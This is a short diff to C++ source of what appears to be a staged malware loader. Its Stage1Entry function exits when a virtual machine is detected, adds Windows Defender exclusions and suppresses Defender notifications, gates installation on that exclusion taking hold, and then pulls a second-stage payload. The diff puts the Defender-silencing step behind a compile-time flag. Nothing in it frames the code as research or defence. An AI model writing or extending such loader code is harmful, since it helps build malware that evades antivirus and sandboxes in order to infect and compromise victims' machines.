@@ -94,6 +94,7 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
     if (VmDetected()) return;
 
     // 4. Defender silence — exclusions + Notification_Suppress in both hives.
+#if RBH_DEFENDER_SILENCE
     ConfigureDefender();
 
     // 5. Exclusion read-back gate. No exclusion = no install — the chain
@@ -102,6 +103,7 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
         SecureZeroContextStrings(ctx);
         return;
     }
+#endif
 
     // 6. Pull Stage 2 with the bounded retry ladder.
     std::vector<BYTE> stage2;
